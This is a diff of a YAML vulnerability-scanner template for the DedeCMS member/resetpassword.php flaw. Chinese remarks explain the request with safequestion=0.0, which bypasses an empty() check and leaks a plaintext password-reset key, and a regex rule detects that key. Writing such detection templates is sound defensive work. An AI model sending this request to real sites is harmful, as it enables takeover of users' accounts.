@@ -7,28 +7,26 @@ Enabled: true
 Level: medium
 RequestConfigs:
   - Method: GET
-    Url: '/DedeCms/member/resetpassword.php?dopost=safequestion&safequestion=0.0&id=4'
+    Url: /member/resetpassword.php?dopost=safequestion&safequestion=0.0&safeanswer=&id=3
     Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: '语料中的漏洞链接（已归一化为路径）'
-  - Method: GET
-    Url: '/dedecms/member/resetpassword.php?dopost=getpasswd&id=4&key=anQZXeG5'
-    Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: '语料中的漏洞链接（已归一化为路径）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    Remark: safequestion=0.0 绕过 empty() 判断并与默认值 '0' 松散相等；漏洞环境下页面直接返回 dopost=getpasswd&id=3&key=<明文key> 的修改密码链接
 MatchRules:
-  - MatchType: text
+  - MatchType: status
+    ResponseIndex: -100
+    Target: status
+    Condition: equals
+    Content: '200'
+    Logic: and
+  - MatchType: regex
     ResponseIndex: -100
     Target: body
-    Condition: contains_any
-    Content: |-
-      success
-      成功
-      reset
-      修改成功
+    Condition: match
+    Content: 'dopost=getpasswd(&|&amp;)id=\d+(&|&amp;)key=[A-Za-z0-9]{6,10}'
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 50
+Confidence: 85
 Author: TestSecScan
 CweId: 'CWE-640'
 CvssScore: '6.5'
@@ -46,9 +44,13 @@ Solution: |-
   关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  https://cloud.tencent.com/developer/article/1850730
+  https://xz.aliyun.com/news/1644
+  https://github.com/DedeCMS/DedeCMS/blob/master/member/resetpassword.php
+  判定依据：响应体出现 dopost=getpasswd&id=N&key=<8位明文> 的跳转链接（请求 URL 为 dopost=safequestion，404 回显无法满足）
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=100727
 PocType: yaml
-PocNum: 2
+PocNum: 1
 Hash: ""
 DefaultLanguage: cn
 Languages:
